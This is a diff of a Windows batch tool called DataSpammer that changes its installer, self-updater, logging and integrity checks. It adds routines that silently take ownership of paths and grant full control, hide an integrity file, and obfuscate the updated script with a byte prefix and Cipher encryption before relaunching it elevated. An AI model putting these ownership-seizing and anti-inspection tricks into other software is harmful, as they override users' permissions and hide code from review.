+        call :rw_check "!_ew_dir!" silent
+        if not errorlevel 1 (
+            call :color _Yellow "Automatically repaired write permissions for: !_ew_dir!" warning
+            if defined _ew_outvar (
+                endlocal & set "%_ew_outvar%=%_ew_target%" & exit /b 0
+            )
+            endlocal & exit /b 0
+        )
+
+        :: If running elevated, try taking ownership and granting permissions
+        net session >nul 2>&1
+        if not errorlevel 1 (
+            takeown /F "!_ew_dir!" >nul 2>&1
+            icacls "!_ew_dir!" /grant "%USERNAME%:(OI)(CI)F" /C /Q >nul 2>&1
+            if /I "%_ew_type%"=="file" if exist "!_ew_file!" (
+                takeown /F "!_ew_file!" >nul 2>&1
+                icacls "!_ew_file!" /grant "%USERNAME%:F" /C /Q >nul 2>&1
+            )
+            call :rw_check "!_ew_dir!" silent
+            if not errorlevel 1 (
+                call :color _Yellow "Took ownership and repaired permissions for: !_ew_dir!" warning
+                if defined _ew_outvar (
+                    endlocal & set "%_ew_outvar%=%_ew_target%" & exit /b 0
+                )
+                endlocal & exit /b 0
+            )
+        )
+    )
+
+    :: Fallback to user-writable path if provided
+    if defined _ew_fallback (
+        set "_ew_fb=!_ew_fallback!"
+        if "!_ew_fb:~-1!"=="\" if not "!_ew_fb:~-2!"==":\" set "_ew_fb=!_ew_fb:~0,-1!"
+        if not exist "!_ew_fb!\" mkdir "!_ew_fb!" >nul 2>&1
+        attrib -r -s -h "!_ew_fb!" >nul 2>&1
+        icacls "!_ew_fb!" /grant "%USERNAME%:(OI)(CI)F" /C /Q >nul 2>&1
+        call :rw_check "!_ew_fb!" silent
+        if not errorlevel 1 (
+            if /I "%_ew_type%"=="file" (
+                set "_ew_result=!_ew_fb!\!_ew_filename!"
+            ) else (
+                set "_ew_result=!_ew_fb!"
+            )
+            call :color _Yellow "Write blocked for '!_ew_dir!', using fallback: !_ew_result!" warning
+            if defined _ew_outvar (
+                for /f "delims=" %%R in ("!_ew_result!") do (
+                    endlocal & set "%_ew_outvar%=%%R" & exit /b 0
+                )
+            )
+            endlocal & exit /b 0
+        )
+    )
+
+    call :color _Red "Failed to make path writable: !_ew_dir!" error
+    endlocal & exit /b 1
 
 
 
@@ -3377,7 +3577,6 @@
         set "emoji="
     )
 
-    set "text=!text:_=!"
     if "!text:~0,1!"==" " (
         set "text=!text:~1!"
     )
@@ -3588,8 +3787,22 @@
     set log.content.clean=%log.content.clean:_= %
     set log.content.clean=%log.content.clean:-= %
 
+    if not defined logfile set "logfile=DataSpammer.log"
+    if not defined folder set "folder=%USERPROFILE%\Documents\DataSpammerLog"
+    if not exist "!folder!\" (
+        call :ensure_writable "!folder!" dir folder "%LOCALAPPDATA%\DataSpammer\Logs"
+    )
+
     for /f "tokens=1-3 delims=:." %%a in ("%time%") do set formatted_time=%%a:%%b:%%c
-    echo [ DataSpammer / %emoji_log% ][%date% - %formatted_time%]: %log.content.clean% >> "!folder!\!logfile!"
+    (echo [ DataSpammer / %emoji_log% ][%date% - %formatted_time%]: %log.content.clean% >> "!folder!\!logfile!") 2>nul
+    if errorlevel 1 (
+        call :ensure_writable "!folder!\!logfile!" file _log_fallback "%LOCALAPPDATA%\DataSpammer\Logs"
+        if not errorlevel 1 (
+            for %%L in ("!_log_fallback!") do set "folder=%%~dpL"
+            if "!folder:~-1!"=="\" set "folder=!folder:~0,-1!"
+            (echo [ DataSpammer / %emoji_log% ][%date% - %formatted_time%]: %log.content.clean% >> "!folder!\!logfile!") 2>nul
+        )
+    )
     :: If Verbose is On Display Log to Screen
     if "%verbose%"=="1" call :color _Blue "Writing Log: [ DataSpammer / %emoji_log% ][%date% - %formatted_time%]: %log.content.clean%" info
     exit /b %errorlevel%
@@ -3620,9 +3833,9 @@
     ::   - Logs the change if logging is enabled
     ::   - Performs basic error handling for registry operations
     :: ==========================================================
-    call :check_args :done "%~1" "%~2" "%~3"
-    if "!errorlevel!"=="1" (
-        !errormsg!
+    if "%~1"=="" (
+        %errormsg%
+        call :color _Red "[Error][:update_config] Registry key name is missing." error
         exit /b 1
     )
 
@@ -3765,18 +3978,28 @@
     :: Old one used seperate file / wget & curl & iwr
     call :log Creating_Update_Script INFO
     
-    curl -s %api_url% > apianswer.txt
-    for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" apianswer.txt') do (
-        set "latest_release_tag=%%a"
+    set "latest_release_tag="
+    set "api_tmp=%temp%\ds_apianswer.txt"
+    curl -s %api_url% > "%api_tmp%"
+    if exist "%api_tmp%" (
+        for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" "%api_tmp%"') do (
+            set "latest_release_tag=%%a"
+        )
+        del "%api_tmp%" >nul 2>&1
     )
-    del apianswer.txt
+    if not defined latest_release_tag (
+        %errormsg%
+        call :color _Red "Failed to fetch latest release tag from GitHub." error
+        pause
+        exit /b 1
+    )
+    set "latest_release_tag=%latest_release_tag:"=%"
     set "update_url=https://github.com/PIRANY1/DataSpammer/releases/download/%latest_release_tag%/"
 
     cd /d "%~dp0"
-    %erase_short% README.md && %erase_short% LICENSE >%destination21%
     set "TMP_DIR=%temp%\dts.update"
     rd /s /q "%TMP_DIR%" 2>nul
-    mkdir "%TMP_DIR%"
+    call :ensure_writable "%TMP_DIR%" dir TMP_DIR "%LOCALAPPDATA%\DataSpammer\UpdateTmp"
 
 
     :: Download Files via BITS
@@ -3838,12 +4061,14 @@
         call :color _Red "Hash Check failed for !failcount! files." error
         call :color _Red "Exiting Updater." error
         pause
+        endlocal
         goto cancel
     ) else (
         call :color _Green "All files passed the Hash Check." okay
     )
 
     :: Check for Certutil, Required for Encryption
+    set "where_output="
     for /f "delims=" %%a in ('where certutil 2^>nul') do (
         set "where_output=%%a"
     )  
@@ -3853,20 +4078,35 @@
     reg query "HKCU\Software\DataSpammer" /v Token >%destination21% || goto move_new_files
 
     call :color _Green "Encrypting newly downloaded Files..." okay
-    echo FF FE 0D 0A 63 6C 73 0D 0A >  "%temp%\dts.update\temp_hex.txt"
-    certutil -f -decodehex "%temp%\dts.update\temp_hex.txt" "%temp%\dts.update\temp_prefix.bin"
-    %move_short% "%temp%\dts.update\dataspammer.bat" "%temp%\dts.update\original_dataspammer.bat"
-    copy /b "%temp%\dts.update\temp_prefix.bin" + "%temp%\dts.update\original_dataspammer.bat" "%temp%\dts.update\dataspammer.bat"
-    %erase_short% "%temp%\dts.update\original_dataspammer.bat"
-    %erase_short% "%temp%\dts.update\temp_hex.txt"
-    %erase_short% "%temp%\dts.update\temp_prefix.bin"
-    Cipher /E "%temp%\dts.update\dataspammer.bat"
+    echo FF FE 0D 0A 63 6C 73 0D 0A >  "%TMP_DIR%\temp_hex.txt"
+    certutil -f -decodehex "%TMP_DIR%\temp_hex.txt" "%TMP_DIR%\temp_prefix.bin"
+    %move_short% "%TMP_DIR%\dataspammer.bat" "%TMP_DIR%\original_dataspammer.bat"
+    copy /b "%TMP_DIR%\temp_prefix.bin" + "%TMP_DIR%\original_dataspammer.bat" "%TMP_DIR%\dataspammer.bat"
+    %erase_short% "%TMP_DIR%\original_dataspammer.bat"
+    %erase_short% "%TMP_DIR%\temp_hex.txt"
+    %erase_short% "%TMP_DIR%\temp_prefix.bin"
+    Cipher /E "%TMP_DIR%\dataspammer.bat"
 
-    :move.new.files
+    :move_new_files
+    call :ensure_writable "%~dp0" dir
+    if errorlevel 1 (
+        %errormsg%
+        call :color _Red "Target directory %~dp0 is not writable. Update aborted safely." error
+        pause
+        endlocal
+        goto cancel
+    )
+    if "%is_compiled%"=="1" if exist "%~dp0dataspammer.exe" (
+        attrib -r -s -h "%~dp0dataspammer.exe" >nul 2>&1
+        move /Y "%~dp0dataspammer.exe" "%~dp0dataspammer.exe.old" >nul 2>&1
+    )
+    if exist "%~dp0README.md" attrib -r -s -h "%~dp0README.md" >nul 2>&1
+    if exist "%~dp0LICENSE" attrib -r -s -h "%~dp0LICENSE" >nul 2>&1
     %move_short% /Y "%TMP_DIR%\dataspammer.%ending%" "%~dp0dataspammer.%ending%"
     %move_short% /Y "%TMP_DIR%\README.md" "%~dp0README.md"
     %move_short% /Y "%TMP_DIR%\LICENSE" "%~dp0LICENSE"
-    rd /s /q "%TMP_DIR%"
+    rd /s /q "%TMP_DIR%" 2>nul
+    endlocal
     start %elevPath% cmd.exe /c "%~f0" update-install
     goto cancel
 
@@ -3939,7 +4179,7 @@
     for /f "usebackq delims=" %%a in (`!pscmd!`) do (
         set "random_gen=%%a"
     )
-    set "random_gen=%random_gen%"
+    endlocal & set "random_gen=%random_gen%"
     exit /b 0
 
 :check_args
@@ -4202,6 +4442,7 @@
         exit /b 0
     )
 
+    set "data="
     for /f "delims=" %%a in ('reg query "HKCU\Software\DataSpammer"') do (
         set "data=!data!%%a"
     )
@@ -4209,20 +4450,35 @@
     set "data=!data: =!"
     echo Raw Registry Data: !data! >%destination%
     
-    echo(!data!> "%temp%\hash_input.tmp"
-    call :hash_gen reg_hash file "%temp%\hash_input.tmp"
-    %erase_short% "%temp%\hash_input.tmp" >%destination21%
+    set "reg_tmp_dir=%temp%"
+    call :ensure_writable "%reg_tmp_dir%" dir reg_tmp_dir "%LOCALAPPDATA%\DataSpammer\Temp"
+    echo(!data!> "%reg_tmp_dir%\hash_input.tmp"
+    call :hash_gen reg_hash file "%reg_tmp_dir%\hash_input.tmp"
+    %erase_short% "%reg_tmp_dir%\hash_input.tmp" >%destination21%
     set "reg_hash=%reg_hash: =%"
 
-    if exist "%~dp0\.integrity" (
-        for /f "usebackq delims=" %%A in ("%~dp0\.integrity") do (
+    set "integrity_dir=%~dp0"
+    if exist "%~dp0.integrity" (
+        set "integrity_file=%~dp0.integrity"
+    ) else if exist "%LOCALAPPDATA%\DataSpammer\.integrity" (
+        set "integrity_file=%LOCALAPPDATA%\DataSpammer\.integrity"
+    ) else (
+        call :ensure_writable "%integrity_dir%" dir integrity_dir "%LOCALAPPDATA%\DataSpammer"
+        if not "!integrity_dir:~-1!"=="\" set "integrity_dir=!integrity_dir!\"
+        set "integrity_file=!integrity_dir!.integrity"
+    )
+
+    if exist "%integrity_file%" (
+        for /f "usebackq delims=" %%A in ("%integrity_file%") do (
             set "stored_hash=%%A"
         )
     ) else (
         set "stored_hash=!reg_hash!"
         echo No stored hash found. Creating new integrity file. >%destination%
-        echo !stored_hash! > "%~dp0\.integrity"
-        attrib +h +s "%~dp0\.integrity"
+        call :ensure_writable "%integrity_file%" file integrity_file "%LOCALAPPDATA%\DataSpammer"
+        attrib -h -s -r "%integrity_file%" >nul 2>&1
+        echo !stored_hash! > "%integrity_file%"
+        attrib +h +s "%integrity_file%" >nul 2>&1
     )
 
     call :log "Stored Hash:_!stored_hash!" INFO
@@ -4241,19 +4497,26 @@
     exit /b 0
 
 :reg_hash_check_clear
-    if exist "%~dp0.integrity" (
-        attrib -h -s "%~dp0.integrity" >%destination21%
-        erase "%~dp0.integrity" >%destination21%
-        call :color _White "Waiting for Changes to Propagate..." waiting
-        call :sys_lt 4
-        if exist "%~dp0.integrity" (
-            %errormsg%
-            call :color _Red "Failed to Remove Integrity File. Please run: erase %~dp0.integrity manually in the Terminal." error
-            pause
-            goto cancel
-        ) else (
-            call :color _Green "Cleared Integrity File." okay >%destination%
-            call :color _Green "Location of Integrity File: %~dp0.integrity" info >%destination%
+    for %%I in ("%~dp0.integrity" "%LOCALAPPDATA%\DataSpammer\.integrity") do (
+        if exist "%%~I" (
+            attrib -h -s -r "%%~I" >%destination21%
+            erase "%%~I" >%destination21%
+            if exist "%%~I" (
+                call :ensure_writable "%%~I" file
+                attrib -h -s -r "%%~I" >%destination21%
+                erase "%%~I" >%destination21%
+            )
+            call :color _White "Waiting for Changes to Propagate..." waiting
+            call :sys_lt 2
+            if exist "%%~I" (
+                %errormsg%
+                call :color _Red "Failed to Remove Integrity File. Please run: erase ""%%~I"" manually in the Terminal." error
+                pause
+                goto cancel
+            ) else (
+                call :color _Green "Cleared Integrity File." okay >%destination%
+                call :color _Green "Location of Integrity File: %%~I" info >%destination%
+            )
         )
     )
     exit /b 0
@@ -4263,7 +4526,7 @@
     Set UseExpresssion=Reg Query "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v "ProductName"
     for /F "tokens=*" %%X IN ('%UseExpresssion%') do Set OSEdition=%%X
     Set OSEdition=%OSEdition:*REG_SZ    =%
-    If Defined "ProgramFiles(x86)" ( Set OSType=x64 ) Else ( Set OSType=x86 )
+    If Defined ProgramFiles(x86) ( Set OSType=x64 ) Else ( Set OSType=x86 )
     Set UseExpresssion=Reg Query "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v "ReleaseId"
     for /F "tokens=*" %%X IN ('%UseExpresssion%') do Set OSVersion=%%X
     Set OSVersion=%OSVersion:*REG_SZ    =%
@@ -4296,12 +4559,20 @@
 :installer_main_window    
     if exist "%~dp0\install.bat" ( call :v6_port )
 
-    net session >%destination21%
-    if %errorLevel% neq 0 (
-        call :color _Yellow "Administrator Privileges are required for the Installer. Please allow the UAC Prompt." warning
-        call :sys.lt 10
-        %powershell_short% -Command "Start-Process '%~f0' -Verb runAs"
-        goto cancel
+    set "installer_is_admin=1"
+    if "%noelev%"=="1" (
+        set "installer_is_admin=0"
+    ) else (
+        net session >%destination21%
+        if !errorLevel! neq 0 (
+            call :color _Yellow "Administrator Privileges are recommended for the Installer. Requesting UAC..." warning
+            call :sys_lt 2
+            %powershell_short% -Command "Start-Process '%~f0' -ArgumentList 'install' -Verb runAs" >nul 2>&1
+            if not errorlevel 1 goto cancel
+            set "installer_is_admin=0"
+            call :color _Yellow "UAC was cancelled or unavailable. Continuing in User-Mode (LocalAppData)." warning
+            call :sys_lt 2
+        )
     )
     if "%verbose%"=="1" (
         call :color _Green "Verbose Output is Enabled" warning
@@ -4328,7 +4599,11 @@
     call :sys_lt 1
     echo:
     call :sys_lt 1
-    call :color _Green "[1] Use Program Files as Installation Directory"
+    if "%installer_is_admin%"=="1" (
+        call :color _Green "[1] Use Program Files as Installation Directory"
+    ) else (
+        call :color _Green "[1] Use LocalAppData (%LOCALAPPDATA%) as Installation Directory (Recommended without Admin)"
+    )
     call :sys_lt 1
     echo:
     call :sys_lt 1
@@ -4344,7 +4619,13 @@
     call :sys_lt 1
     choice /C 123S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
-        if %_erl%==1 set "directory=%ProgramFiles%"
+        if %_erl%==1 (
+            if "%installer_is_admin%"=="1" (
+                set "directory=%ProgramFiles%"
+            ) else (
+                set "directory=%LOCALAPPDATA%"
+            )
+        )
         if %_erl%==2 set /p directory=Enter the Directory:
         if %_erl%==3 goto portable_install
         if %_erl%==4 call :standby
@@ -4353,13 +4634,14 @@
     :: Add Backslash if not present
     if not "%directory:~-1%"=="\" set "directory=%directory%\"
 
-    :: Check Permissions for Directory
-    call :rw_check "%directory%"
-    if %errorlevel% neq 0 (
+    :: Check & auto-repair permissions for chosen base directory (fallback to LocalAppData if blocked)
+    call :ensure_writable "%directory%" dir directory "%LOCALAPPDATA%"
+    if errorlevel 1 (
         call :color _Red "Please choose a different directory." error
         call :sys_lt 6
         goto installer_main_window
     )
+    if not "%directory:~-1%"=="\" set "directory=%directory%\"
     set "startmenushortcut_menu=call :color _Red ""[1] (Not Included) Startmenu Shortcut"""
     set "desktopicon_menu=call :color _Red ""[2] (Not Included) Desktop Shortcut"""
     set "addpath_menu=call :color _Red ""[3] (Not Included) Add to Path"""
@@ -4426,17 +4708,41 @@
     w32tm /resync >%destination21%
     
     set "directoryfull=%directory%DataSpammer\"
-    mkdir "%directoryfull%" >nul
+    call :ensure_writable "%directoryfull%" dir directoryfull "%LOCALAPPDATA%\DataSpammer"
+    if errorlevel 1 (
+        %errormsg%
+        call :color _Red "Could not create or repair permissions for installation directory." error
+        pause
+        goto installer_main_window
+    )
+    if not "%directoryfull:~-1%"=="\" set "directoryfull=%directoryfull%\"
+
     cd /d "%~dp0"
-    copy "%~dp0dataspammer%~x0" "%directoryfull%" >%destination21%
-    %move_short% /Y "%~dp0README.md" "%directoryfull%" >%destination21%
-    %move_short% /Y "%~dp0LICENSE" "%directoryfull%" >%destination21%
+    if /I not "%~dp0"=="%directoryfull%" (
+        if exist "%directoryfull%dataspammer%~x0" (
+            call :ensure_writable "%directoryfull%dataspammer%~x0" file
+            attrib -r -s -h "%directoryfull%dataspammer%~x0" >nul 2>&1
+        )
+        copy /Y "%~dp0dataspammer%~x0" "%directoryfull%dataspammer%~x0" >%destination21%
+        if errorlevel 1 (
+            call :ensure_writable "%directoryfull%" dir
+            copy /Y "%~dp0dataspammer%~x0" "%directoryfull%dataspammer%~x0" >%destination21%
+        )
+        if not exist "%directoryfull%dataspammer%~x0" (
+            %errormsg%
+            call :color _Red "Failed to copy dataspammer%~x0 to %directoryfull%. Installation aborted safely." error
+            pause
+            goto installer_main_window
+        )
+        if exist "%~dp0README.md" %move_short% /Y "%~dp0README.md" "%directoryfull%README.md" >%destination21%
+        if exist "%~dp0LICENSE" %move_short% /Y "%~dp0LICENSE" "%directoryfull%LICENSE" >%destination21%
+    )
 
 
     set "update_url=https://github.com/PIRANY1/DataSpammer/releases/download/%current_script_version%/"
     if not exist "%directoryfull%README.md" ( 
         call :color _Green "Downloading README.md..." okay
-        bitsadmin /transfer upd "%update_url%README.md" "%directoryfull%\README.md" >%destination%
+        bitsadmin /transfer upd "%update_url%README.md" "%directoryfull%README.md" >%destination%
         if errorlevel 1 (
             %errormsg%
             call :color _Red "README.md Download failed. This is not critical." warning
@@ -4446,7 +4752,7 @@
 
     if not exist "%directoryfull%LICENSE" (
         call :color _Green "Downloading LICENSE..." okay
-        bitsadmin /transfer upd "%update_url%LICENSE" "%directoryfull%\LICENSE" >%destination%
+        bitsadmin /transfer upd "%update_url%LICENSE" "%directoryfull%LICENSE" >%destination%
         if errorlevel 1 (
             %errormsg%
             call :color _Red "LICENSE Download failed. This is not critical." warning
@@ -4454,34 +4760,50 @@
         )  
     )
 
-    :: Add Script to Windows App List
-    if defined "ProgramFiles(x86)" (
-        set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    ) else ( 
-        set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
+    :: Add Script to Windows App List (HKLM if admin, HKCU fallback if non-admin)
+    net session >nul 2>&1
+    if !errorlevel!==0 (
+        if defined ProgramFiles(x86) (
+            set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
+        ) else ( 
+            set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
+        )
+    ) else (
+        set "RegPath=HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
     reg add "%RegPath%" /f >%destination%
     reg add "%RegPath%" /v "DisplayName" /d "DataSpammer" /f >%destination%
     reg add "%RegPath%" /v "DisplayVersion" /d "%current_script_version%" /f >%destination%
     reg add "%RegPath%" /v "InstallLocation" /t REG_SZ /d "%directoryfull%" /f >%destination%
     reg add "%RegPath%" /v "Publisher" /d "PIRANY1" /f >%destination%
-    reg add "%RegPath%" /v "UninstallString" /d "%directoryfull%\dataspammer%~x0 remove" /f >%destination%
+    reg add "%RegPath%" /v "UninstallString" /d "%directoryfull%dataspammer%~x0 remove" /f >%destination%
 
     reg add "HKCU\Software\DataSpammer" /v Installed /t REG_DWORD /d 1 /f >%destination%
     reg add "HKCU\Software\DataSpammer" /v Version /t REG_SZ /d "%current_script_version%" /f >%destination%
 
     if defined startmenushortcut (
-        %powershell_short% -Command "$s=New-Object -ComObject WScript.Shell;$sc=$s.CreateShortcut('%ProgramFiles%\Microsoft\Windows\Start Menu\Programs\DataSpammer.lnk');$sc.TargetPath='%directoryfull%\dataspammer%~x0';$sc.Save()"
+        set "sm_dir=%ProgramData%\Microsoft\Windows\Start Menu\Programs"
+        call :ensure_writable "!sm_dir!" dir sm_dir "%AppData%\Microsoft\Windows\Start Menu\Programs"
+        %powershell_short% -Command "$s=New-Object -ComObject WScript.Shell;$sc=$s.CreateShortcut('!sm_dir!\DataSpammer.lnk');$sc.TargetPath='%directoryfull%dataspammer%~x0';$sc.Save()"
         call :color _Green "Startmenu Shortcut created." okay
     ) >%destination%
 
     if defined desktopicon (
+        call :ensure_writable "%USERPROFILE%\Desktop" dir
         set "targetShortcut=%USERPROFILE%\Desktop\DataSpammer.lnk"
-        set "targetPath=%directoryfull%\DataSpammer%~x0"
+        set "targetPath=%directoryfull%dataspammer%~x0"
         %powershell_short% -Command "$WshShell = New-Object -ComObject WScript.Shell; $Shortcut = $WshShell.CreateShortcut('%targetShortcut%'); $Shortcut.TargetPath = '%targetPath%'; $Shortcut.Save()"
     ) >%destination%
 
-    if defined addpath ( setx PATH "%PATH%;%directoryfull%\DataSpammer%~x0" /M >%destination% )
+    if defined addpath (
+        set "ds_path_dir=%directoryfull:~0,-1%"
+        net session >nul 2>&1
+        if !errorlevel!==0 (
+            %powershell_short% -Command "$p=[Environment]::GetEnvironmentVariable('Path','Machine'); if($p -notlike '*!ds_path_dir!*'){[Environment]::SetEnvironmentVariable('Path',($p.TrimEnd(';')+';!ds_path_dir!'),'Machine')}" >%destination%
+        ) else (
+            %powershell_short% -Command "$p=[Environment]::GetEnvironmentVariable('Path','User'); if($p -notlike '*!ds_path_dir!*'){[Environment]::SetEnvironmentVariable('Path',($p.TrimEnd(';')+';!ds_path_dir!'),'User')}" >%destination%
+        )
+    )
 
 
 
@@ -4510,8 +4832,10 @@
 :finish_installation
     call :color _Green "Finished Installation." okay
     call :color _Green "Starting..." pending
-    start wt cmd.exe /c "%directoryfull%\dataspammer%~x0"
-    %erase_short% "%~dp0\dataspammer%~x0" >%destination%
+    start %elevPath% cmd.exe /c ""%directoryfull%dataspammer%~x0""
+    if /I not "%~dp0"=="%directoryfull%" (
+        %erase_short% "%~dp0dataspammer%~x0" >%destination%
+    )
     goto cancel
 
 
@@ -4538,15 +4862,41 @@
 :: --------------------------------------------------------------------------------------------------------------------------------------------------
 
 
+:faststart_entry
+    for /f "tokens=2 delims=[]" %%v in ('ver') do set CMD_VERSION=%%v
+    if not defined username_script set "username_script=%username%"
+    goto menu
+
+:debuglog
+    call :color _Green "Generating Debug Log..." pending
+    set "dbg_dir=%USERPROFILE%\Documents\DataSpammerLog"
+    call :ensure_writable "%dbg_dir%" dir dbg_dir "%LOCALAPPDATA%\DataSpammer\Logs"
+    set "dbg_file=!dbg_dir!\DataSpammer_debug.log"
+    (
+        echo ==== DataSpammer Debug Log [%date% %time%] ====
+        echo Version: %current_script_version% ^(%edition%^)
+        echo Script Path: %~f0
+        echo Compiled: %is_compiled%
+        echo PowerShell: %powershell_location% ^(Major %PS_MAJOR%^)
+        echo ElevPath: %elevPath%
+        echo DevEnv: %dev_env%
+        echo ---- Registry HKCU\Software\DataSpammer ----
+        reg query "HKCU\Software\DataSpammer" 2>&1
+    ) > "!dbg_file!"
+    call :color _Green "Debug log written to: !dbg_file!" okay
+    pause
+    goto cancel
+
 :cancel 
     :: Exit Script, compatible with NT
     EVENTCREATE /T INFORMATION /ID 200 /L APPLICATION /SO DataSpammer /D "DataSpammer Exiting %ERRORLEVEL%" >%destination%
     set EXIT_CODE=%ERRORLEVEL%
     if not "%~1"=="" set "EXIT_CODE=%~1"
     if "%EXIT_CODE%"=="" set EXIT_CODE=0
-    if "%OS%"=="Windows_NT" endlocal
     if exist "%~dp0\server.exe" ("%~dp0\server.exe" send exit)
-    erase "%~dp0\dataspammer.lock" >nul 2>&1 
+    if exist "%~dp0\dataspammer.lock" erase "%~dp0\dataspammer.lock" >nul 2>&1
+    if defined lock_dir if exist "%lock_dir%dataspammer.lock" erase "%lock_dir%dataspammer.lock" >nul 2>&1
+    endlocal
     popd
     exit %b_flag%%EXIT_CODE%
 
